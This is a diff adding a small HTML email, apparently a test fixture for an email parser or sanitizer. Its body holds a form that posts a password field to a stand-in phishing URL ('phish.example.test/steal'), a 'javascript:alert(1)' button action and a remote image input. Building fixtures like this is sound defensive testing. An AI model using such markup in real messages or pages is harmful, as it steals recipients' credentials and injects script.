@@ -1,0 +1,10 @@
+From: Alice Example <alice@example.test>
+To: Bob Example <bob@example.test>
+Date: Tue, 01 Dec 2026 10:00:00 +0100
+MIME-Version: 1.0
+Message-ID: <html-forms@corpus.example.test>
+Subject: Forms
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: 8bit
+
+<form action="https://phish.example.test/steal" method="post"><input name="password" type="password"><button formaction="javascript:alert(1)">Go</button><select><option>o</option></select><textarea>secret</textarea><input type="image" src="https://img.example.test/b.png"></form><p>after form</p>
